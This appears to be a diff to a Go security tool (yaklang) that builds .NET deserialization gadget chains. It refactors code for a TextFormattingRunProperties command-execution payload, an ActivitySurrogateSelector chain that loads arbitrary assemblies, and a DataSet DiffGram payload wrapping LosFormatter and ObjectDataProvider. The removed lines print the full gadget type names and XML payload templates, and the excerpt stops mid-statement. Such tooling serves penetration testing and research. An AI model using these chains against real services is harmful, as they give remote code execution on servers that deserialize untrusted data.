@@ -32,7 +32,6 @@ package dotnet
 
 import (
 	"bytes"
-	"embed"
 	"encoding/base64"
 	"encoding/json"
 	"encoding/xml"
@@ -44,12 +43,9 @@ import (
 	"github.com/yaklang/yaklang/common/utils"
 )
 
-//go:embed data
-var data embed.FS
-
 // ReadGadget reads a gadget chain file by gadget name and formatter.
 func ReadGadget(gadgetName, formatter string) ([]byte, error) {
-	gadget, err := data.ReadFile(path.Join("data", formatter, gadgetName+".bin"))
+	gadget, err := readResource(path.Join("data", formatter, gadgetName+".bin"))
 	if err != nil {
 		return nil, fmt.Errorf("dotnet.ReadGadget: %w", err)
 	}
@@ -99,7 +95,7 @@ func TextFormattingRunPropertiesBinaryFormatter(cmd string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	gadget = bytes.Replace(gadget, []byte("mspaint.exe"), []byte(escapedCmd), 1)
+	gadget = bytes.Replace(gadget, []byte(lookupValue("text_formatting_command_placeholder")), []byte(escapedCmd), 1)
 	gadget = bytes.Replace(gadget, []byte(xmlLen7Bit), Write7BitEncodedInt(xmlLenBase+len(escapedCmd)), 1)
 
 	return string(gadget), nil
@@ -129,9 +125,9 @@ func IsValidXML(data []byte) bool {
 }
 
 func CreateAxHostStateDLL(dllBytes []byte, formatter string) (string, error) {
-	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: "System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}
-	className := "System.Windows.Forms.AxHost+State"
-	memberNames := []string{"PropertyBagBinary"}
+	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: lookupLibrary("system_windows_forms")}
+	className := lookupClass("axhost_state")
+	memberNames := []string{lookupMember("property_bag_binary")}
 	additionalInfo := []any{PrimitiveTypeEnum["Byte"]}
 	memberValues := []any{MemberReferenceRecord{IDRef: 3}}
 	memberTypes := []string{
@@ -199,8 +195,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, serializationHeaderRecord)
 
 	// SCWMT OBJECTID 1
-	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: "System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}
-	memberNames := []string{"_items", "_size", "_version"}
+	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: lookupLibrary("system_windows_forms")}
+	memberNames := []string{lookupMember("items"), lookupMember("size"), lookupMember("version")}
 	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeObjectArray, BinaryTypePrimitive, BinaryTypePrimitive}, memberNames, []any{PrimitiveTypeEnum["Int32"], PrimitiveTypeEnum["Int32"]})
 	if err != nil {
 		return "", err
@@ -208,7 +204,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	systemClassWithMembersAndTypesID1 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    1,
-			Name:        "System.Collections.Generic.List`1[[System.Object, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]",
+			Name:        lookupClass("list_object"),
 			MemberCount: len(memberNames),
 			MemberNames: memberNames,
 		},
@@ -235,10 +231,10 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	}
 
 	// binlib
-	binaryLibrary1 := BinaryLibraryRecord{ID: 14, Library: "System.Workflow.ComponentModel, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35"}
+	binaryLibrary1 := BinaryLibraryRecord{ID: 14, Library: lookupLibrary("system_workflow_componentmodel")}
 
 	// InnerClassValue
-	memberTypeInfoID4, err := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeObjectArray}, []string{memberTypeField, "memberDatas"}, []any{"System.UnitySerializationHolder"})
+	memberTypeInfoID4, err := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeObjectArray}, []string{memberTypeField, lookupMember("member_datas")}, []any{lookupClass("unity_serialization_holder")})
 	if err != nil {
 		return "", err
 	}
@@ -246,8 +242,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	classWithMembersAndTypesID4 := ClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    4,
-			Name:        "System.Workflow.ComponentModel.Serialization.ActivitySurrogateSelector+ObjectSurrogate+ObjectSerializedRef",
-			MemberNames: []string{memberTypeField, "memberDatas"},
+			Name:        lookupClass("activity_surrogate_object_ref"),
+			MemberNames: []string{memberTypeField, lookupMember("member_datas")},
 		},
 		MemberTypeInfo: memberTypeInfoID4,
 		LibraryID:      14,
@@ -333,12 +329,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, classWithIDRecordID11)
 
 	// SystemClassWithMembersAndTypesID12
-	ID12MemberNames := []string{"LoadFactor", "Version", "Comparer", "HashCodeProvider", "HashSize", "Keys", "Values"}
+	ID12MemberNames := []string{lookupMember("load_factor"), lookupMember("version_title"), lookupMember("comparer"), lookupMember("hash_code_provider"), lookupMember("hash_size"), lookupMember("keys"), lookupMember("values")}
 	ID12MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypeSystemClass, BinaryTypeSystemClass, BinaryTypePrimitive, BinaryTypeObjectArray, BinaryTypeObjectArray}, ID12MemberNames, []any{
 		PrimitiveTypeEnum["Single"],
 		PrimitiveTypeEnum["Int32"],
-		"System.Collections.IComparer",
-		"System.Collections.IHashCodeProvider",
+		lookupClass("icomparer"),
+		lookupClass("ihashcodeprovider"),
 		PrimitiveTypeEnum["Int32"],
 	})
 	if err != nil {
@@ -347,7 +343,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	systemClassWithMembersAndTypesID12 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    12,
-			Name:        "System.Collections.Hashtable",
+			Name:        lookupClass("hashtable"),
 			MemberCount: len(ID12MemberNames),
 			MemberNames: ID12MemberNames,
 		},
@@ -373,7 +369,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, arraySinglePrimitiveID13)
 
 	// SystemClassWithMembersAndTypesID15
-	ID15MemberNames := []string{"Data", "UnityType", memberAssemblyName}
+	ID15MemberNames := []string{lookupMember("data"), lookupMember("unity_type"), memberAssemblyName}
 	ID15MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypePrimitive, BinaryTypeString}, ID15MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
 	})
@@ -384,15 +380,15 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	systemClassWithMembersAndTypesID15 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    15,
-			Name:        "System.UnitySerializationHolder",
+			Name:        lookupClass("unity_serialization_holder"),
 			MemberCount: len(ID15MemberNames),
 			MemberNames: ID15MemberNames,
 		},
 		MemberTypeInfo: ID15MemberTypeInfo,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 33, Value: "System.Linq.Enumerable+WhereSelectEnumerableIterator`2[[System.Byte[], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Reflection.Assembly, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 33, Value: lookupClass("linq_where_select_bytes_to_assembly")},
 			PrimitiveInt32(4),
-			BinaryObjectString{ObjectID: 34, Value: "System.Core, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"},
+			BinaryObjectString{ObjectID: 34, Value: lookupLibrary("system_core")},
 		},
 	}
 	records = append(records, systemClassWithMembersAndTypesID15)
@@ -422,7 +418,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 37,
-				Value:    "System.Linq.Enumerable+WhereSelectEnumerableIterator`2[[System.Reflection.Assembly, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Collections.Generic.IEnumerable`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]",
+				Value:    lookupClass("linq_where_select_assembly_to_enumerable"),
 			},
 			4,
 			MemberReferenceRecord{IDRef: 34},
@@ -455,7 +451,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 41,
-				Value:    "System.Linq.Enumerable+WhereSelectEnumerableIterator`2[[System.Collections.Generic.IEnumerable`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]",
+				Value:    lookupClass("linq_where_select_enumerable_to_enumerator"),
 			},
 			4,
 			MemberReferenceRecord{IDRef: 34},
@@ -488,7 +484,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 45,
-				Value:    "System.Linq.Enumerable+WhereSelectEnumerableIterator`2[[System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]",
+				Value:    lookupClass("linq_where_select_enumerator_to_type"),
 			},
 			4,
 			MemberReferenceRecord{IDRef: 34},
@@ -521,7 +517,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 0x32,
-				Value:    "System.Linq.Enumerable+WhereSelectEnumerableIterator`2[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Object, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]",
+				Value:    lookupClass("linq_where_select_type_to_object"),
 			},
 			4,
 			MemberReferenceRecord{IDRef: 34},
@@ -554,12 +550,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 54,
-				Value:    "System.Web.UI.WebControls.PagedDataSource",
+				Value:    lookupClass("paged_data_source"),
 			},
 			4,
 			BinaryObjectString{
 				ObjectID: 55,
-				Value:    "System.Web, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a",
+				Value:    lookupLibrary("system_web"),
 			},
 		},
 	}
@@ -590,12 +586,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		MemberValues: []any{
 			BinaryObjectString{
 				ObjectID: 57,
-				Value:    "System.ComponentModel.Design.DesignerVerb",
+				Value:    lookupClass("designer_verb"),
 			},
 			4,
 			BinaryObjectString{
 				ObjectID: 58,
-				Value:    "System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+				Value:    lookupLibrary("system"),
 			},
 		},
 	}
@@ -618,7 +614,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 				MemberValues: []any{
 					BinaryObjectString{
 						ObjectID: 61,
-						Value:    "System.Runtime.Remoting.Channels.AggregateDictionary",
+						Value:    lookupClass("aggregate_dictionary"),
 					},
 					4,
 					BinaryObjectString{
@@ -670,7 +666,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, arraySingleObjectID32)
 
 	// SCWMT O36
-	ID36MemberNames := []string{"Delegate", "method0"}
+	ID36MemberNames := []string{lookupMember("delegate"), lookupMember("method0")}
 	ID36MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeSystemClass}, ID36MemberNames, []any{
 		delegateEntryClass,
 		memberInfoHolderClass,
@@ -682,7 +678,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	systemClassWithMembersAndTypesID36 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    36,
-			Name:        "System.DelegateSerializationHolder",
+			Name:        lookupClass("delegate_serialization_holder"),
 			MemberCount: len(ID36MemberNames),
 			MemberNames: ID36MemberNames,
 		},
@@ -761,7 +757,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, classWithIDRecordID59)
 
 	// SCWMT O66
-	ID66MemberNames := []string{memberTypeField, "assembly", "target", "targetTypeAssembly", "targetTypeName", "methodName", "delegateEntry"}
+	ID66MemberNames := []string{memberTypeField, lookupMember("assembly"), lookupMember("target"), lookupMember("target_type_assembly"), lookupMember("target_type_name"), lookupMember("method_name"), lookupMember("delegate_entry")}
 	ID66MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeObject, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeSystemClass}, ID66MemberNames, []any{
 		delegateEntryClass,
 	})
@@ -778,11 +774,11 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		},
 		MemberTypeInfo: ID66MemberTypeInfo,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 80, Value: "System.Func`2[[System.Byte[], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Reflection.Assembly, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 80, Value: lookupClass("func2_bytes_to_assembly")},
 			MemberReferenceRecord{IDRef: 62},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 62},
-			BinaryObjectString{ObjectID: 82, Value: "System.Reflection.Assembly"},
+			BinaryObjectString{ObjectID: 82, Value: lookupClass("assembly")},
 			BinaryObjectString{ObjectID: 83, Value: "Load"},
 			ObjectNullRecord{},
 		},
@@ -790,10 +786,10 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, systemClassWithMembersAndTypesID66)
 
 	// SCWMT O67
-	ID67MemberNames := []string{"Name", memberAssemblyName, memberClassName, "Signature", "Signature2", "MemberType", "GenericArguments"}
+	ID67MemberNames := []string{lookupMember("name"), memberAssemblyName, memberClassName, lookupMember("signature"), lookupMember("signature2"), lookupMember("member_type"), lookupMember("generic_arguments")}
 	ID67MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypePrimitive, BinaryTypeSystemClass}, ID67MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
-		"System.Type[]",
+		lookupClass("type_array"),
 	})
 
 	if err != nil {
@@ -812,8 +808,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 83},
 			MemberReferenceRecord{IDRef: 62},
 			MemberReferenceRecord{IDRef: 82},
-			BinaryObjectString{ObjectID: 86, Value: "System.Reflection.Assembly Load(Byte[])"},
-			BinaryObjectString{ObjectID: 87, Value: "System.Reflection.Assembly Load(System.Byte[])"},
+			BinaryObjectString{ObjectID: 86, Value: lookupClass("assembly_load_signature_short")},
+			BinaryObjectString{ObjectID: 87, Value: lookupClass("assembly_load_signature")},
 			8,
 			ObjectNullRecord{},
 		},
@@ -825,12 +821,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   68,
 		MetadataID: 66,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 88, Value: "System.Func`2[[System.Reflection.Assembly, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Collections.Generic.IEnumerable`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 88, Value: lookupClass("func2_assembly_to_enumerable")},
 			MemberReferenceRecord{IDRef: 62},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 62},
 			MemberReferenceRecord{IDRef: 82},
-			BinaryObjectString{ObjectID: 91, Value: "GetTypes"},
+			BinaryObjectString{ObjectID: 91, Value: lookupMember("get_types")},
 			ObjectNullRecord{},
 		},
 	}
@@ -844,8 +840,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 91},
 			MemberReferenceRecord{IDRef: 62},
 			MemberReferenceRecord{IDRef: 82},
-			BinaryObjectString{ObjectID: 94, Value: "System.Type[] GetTypes()"},
-			BinaryObjectString{ObjectID: 95, Value: "System.Type[] GetTypes()"},
+			BinaryObjectString{ObjectID: 94, Value: lookupClass("type_array_gettypes_signature")},
+			BinaryObjectString{ObjectID: 95, Value: lookupClass("type_array_gettypes_signature")},
 			8, // Corresponds with Val6 of the referenced object
 			ObjectNullRecord{},
 		},
@@ -857,12 +853,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   70,
 		MetadataID: 66,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 96, Value: "System.Func`2[[System.Collections.Generic.IEnumerable`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 96, Value: lookupClass("func2_enumerable_to_enumerator")},
 			MemberReferenceRecord{IDRef: 62},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 62},
-			BinaryObjectString{ObjectID: 98, Value: "System.Collections.Generic.IEnumerable`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
-			BinaryObjectString{ObjectID: 99, Value: "GetEnumerator"},
+			BinaryObjectString{ObjectID: 98, Value: lookupClass("ienumerable_type")},
+			BinaryObjectString{ObjectID: 99, Value: lookupMember("get_enumerator")},
 			ObjectNullRecord{},
 		},
 	}
@@ -876,8 +872,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 0x63},
 			MemberReferenceRecord{IDRef: 0x3e},
 			MemberReferenceRecord{IDRef: 0x62},
-			BinaryObjectString{ObjectID: 0x66, Value: "System.Collections.Generic.IEnumerator`1[System.Type] GetEnumerator()"},
-			BinaryObjectString{ObjectID: 0x67, Value: "System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]] GetEnumerator()"},
+			BinaryObjectString{ObjectID: 0x66, Value: lookupClass("ienumerator_type_get_enumerator_simple")},
+			BinaryObjectString{ObjectID: 0x67, Value: lookupClass("ienumerator_type_get_enumerator")},
 			8, // Corresponds with referenced, like classWithID18
 			ObjectNullRecord{},
 		},
@@ -889,12 +885,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   0x48,
 		MetadataID: 0x42,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 0x68, Value: "System.Func`2[[System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Boolean, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 0x68, Value: lookupClass("func2_enumerator_to_boolean")},
 			MemberReferenceRecord{IDRef: 0x3e},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 0x3e},
-			BinaryObjectString{ObjectID: 0x6a, Value: "System.Collections.IEnumerator"},
-			BinaryObjectString{ObjectID: 0x6b, Value: "MoveNext"},
+			BinaryObjectString{ObjectID: 0x6a, Value: lookupClass("ienumerator")},
+			BinaryObjectString{ObjectID: 0x6b, Value: lookupMember("move_next")},
 			ObjectNullRecord{},
 		},
 	}
@@ -909,7 +905,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 0x3e},
 			MemberReferenceRecord{IDRef: 0x6a},
 			BinaryObjectString{ObjectID: 0x6e, Value: "Boolean MoveNext()"},
-			BinaryObjectString{ObjectID: 0x6f, Value: "System.Boolean MoveNext()"},
+			BinaryObjectString{ObjectID: 0x6f, Value: lookupClass("boolean_movenext_signature")},
 			8, // Corresponds with referenced, like classWithID18
 			ObjectNullRecord{},
 		},
@@ -921,12 +917,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   0x4a,
 		MetadataID: 0x42,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 0x70, Value: "System.Func`2[[System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]], mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 0x70, Value: lookupClass("func2_enumerator_to_type")},
 			MemberReferenceRecord{IDRef: 0x3e},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 0x3e},
-			BinaryObjectString{ObjectID: 0x72, Value: "System.Collections.Generic.IEnumerator`1[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
-			BinaryObjectString{ObjectID: 0x73, Value: "get_Current"},
+			BinaryObjectString{ObjectID: 0x72, Value: lookupClass("ienumerator_type")},
+			BinaryObjectString{ObjectID: 0x73, Value: lookupMember("get_current")},
 			ObjectNullRecord{},
 		},
 	}
@@ -940,8 +936,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 0x73},
 			MemberReferenceRecord{IDRef: 0x3e},
 			MemberReferenceRecord{IDRef: 0x72},
-			BinaryObjectString{ObjectID: 0x76, Value: "System.Type get_Current()"},
-			BinaryObjectString{ObjectID: 0x77, Value: "System.Type get_Current()"},
+			BinaryObjectString{ObjectID: 0x76, Value: lookupClass("type_get_current_signature")},
+			BinaryObjectString{ObjectID: 0x77, Value: lookupClass("type_get_current_signature")},
 			8,
 			ObjectNullRecord{},
 		},
@@ -953,12 +949,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   0x4c,
 		MetadataID: 0x42,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 0x78, Value: "System.Func`2[[System.Type, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089],[System.Object, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]"},
+			BinaryObjectString{ObjectID: 0x78, Value: lookupClass("func2_type_to_object")},
 			MemberReferenceRecord{IDRef: 0x3e},
 			ObjectNullRecord{},
 			MemberReferenceRecord{IDRef: 0x3e},
-			BinaryObjectString{ObjectID: 0x7a, Value: "System.Activator"},
-			BinaryObjectString{ObjectID: 0x7b, Value: "CreateInstance"},
+			BinaryObjectString{ObjectID: 0x7a, Value: lookupClass("activator")},
+			BinaryObjectString{ObjectID: 0x7b, Value: lookupMember("create_instance")},
 			ObjectNullRecord{},
 		},
 	}
@@ -972,8 +968,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 			MemberReferenceRecord{IDRef: 0x7b},
 			MemberReferenceRecord{IDRef: 0x3e},
 			MemberReferenceRecord{IDRef: 0x7a},
-			BinaryObjectString{ObjectID: 0x7e, Value: "System.Object CreateInstance(System.Type)"},
-			BinaryObjectString{ObjectID: 0x7f, Value: "System.Object CreateInstance(System.Type)"},
+			BinaryObjectString{ObjectID: 0x7e, Value: lookupClass("object_createinstance_signature")},
+			BinaryObjectString{ObjectID: 0x7f, Value: lookupClass("object_createinstance_signature")},
 			8,
 			ObjectNullRecord{},
 		},
@@ -985,7 +981,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 		ObjectID:   0x4e,
 		MetadataID: 0xf,
 		MemberValues: []any{
-			BinaryObjectString{ObjectID: 0x80, Value: "System.ComponentModel.Design.CommandID"},
+			BinaryObjectString{ObjectID: 0x80, Value: lookupClass("command_id")},
 			4,
 			MemberReferenceRecord{IDRef: 0x3a},
 		},
@@ -1006,7 +1002,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	records = append(records, arraySingleObjectID79)
 
 	// SCWMT O130
-	ID130MemberNames := []string{"_a", "_b", "_c", "_d", "_e", "_f", "_g", "_h", "_i", "_j", "_k"}
+	ID130MemberNames := []string{lookupMember("guid_a"), lookupMember("guid_b"), lookupMember("guid_c"), lookupMember("guid_d"), lookupMember("guid_e"), lookupMember("guid_f"), lookupMember("guid_g"), lookupMember("guid_h"), lookupMember("guid_i"), lookupMember("guid_j"), lookupMember("guid_k")}
 	ID130MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive}, ID130MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
 		PrimitiveTypeEnum["Int16"],
@@ -1027,7 +1023,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	systemClassWithMembersAndTypesID130 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    130,
-			Name:        "System.Guid",
+			Name:        lookupClass("guid"),
 			MemberCount: len(ID130MemberNames),
 			MemberNames: ID130MemberNames,
 		},
@@ -1074,48 +1070,26 @@ func CreateDataSetXMLDiffGram(payloadIn string) (string, error) {
 	name0 := randomLettersRange(3, 8)
 	name1 := randomLettersRange(3, 8)
 	name2 := randomLettersRange(3, 8)
-	string0 := `<xs:schema xmlns="" xmlns:xs="http://www.w3.org/2001/XMLSchema" xmlns:msdata="urn:schemas-microsoft-com:xml-msdata" id="` + name0 + `">
-                <xs:element name="` + name0 + `" msdata:IsDataSet="true" msdata:UseCurrentLocale="true">
-                    <xs:complexType>
-                        <xs:choice minOccurs="0" maxOccurs="unbounded">
-                            <xs:element name="` + name1 + `">
-                                <xs:complexType>
-                                    <xs:sequence>
-                                        <xs:element name="` + name2 + `" msdata:DataType="System.Collections.Generic.List` + "`" + `1[[System.Data.Services.Internal.ExpandedWrapper` + "`" + `2[[System.Web.UI.LosFormatter, System.Web, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a],[System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35]], System.Data.Services, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089]]" type="xs:anyType" minOccurs="0"/>
-                                    </xs:sequence>
-                                </xs:complexType>
-                            </xs:element>
-                        </xs:choice>
-                    </xs:complexType>
-                </xs:element>
-            </xs:schema>`
+	string0 := strings.NewReplacer(
+		"{{name0}}", name0,
+		"{{name1}}", name1,
+		"{{name2}}", name2,
+	).Replace(lookupTemplate("dataset_xml_schema.tmpl"))
 
 	b64String := make([]byte, base64.StdEncoding.EncodedLen(len(payloadIn)))
 	base64.StdEncoding.Encode(b64String, []byte(payloadIn))
 	payloadB64 := string(b64String)
 
-	string1 := `<diffgr:diffgram xmlns:msdata="urn:schemas-microsoft-com:xml-msdata" xmlns:diffgr="urn:schemas-microsoft-com:xml-diffgram-v1">
-                <` + name0 + `>
-                    <` + name1 + ` diffgr:id="Table" msdata:rowOrder="0" diffgr:hasChanges="inserted">
-                        <` + name2 + ` xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema">
-                            <ExpandedWrapperOfLosFormatterObjectDataProvider xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" >
-                                <ExpandedElement/>
-                                <ProjectedProperty0>
-                                    <MethodName>Deserialize</MethodName>
-                                    <MethodParameters>
-                                        <anyType xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xsi:type="xsd:string">` + payloadB64 + `</anyType>
-                                    </MethodParameters>
-                                    <ObjectInstance xsi:type="LosFormatter"></ObjectInstance>
-                                </ProjectedProperty0>
-                            </ExpandedWrapperOfLosFormatterObjectDataProvider>
-                        </` + name2 + `>
-                    </` + name1 + `>
-                </` + name0 + `>
-            </diffgr:diffgram>`
+	string1 := strings.NewReplacer(
+		"{{name0}}", name0,
+		"{{name1}}", name1,
+		"{{name2}}", name2,
+		"{{payload}}", payloadB64,
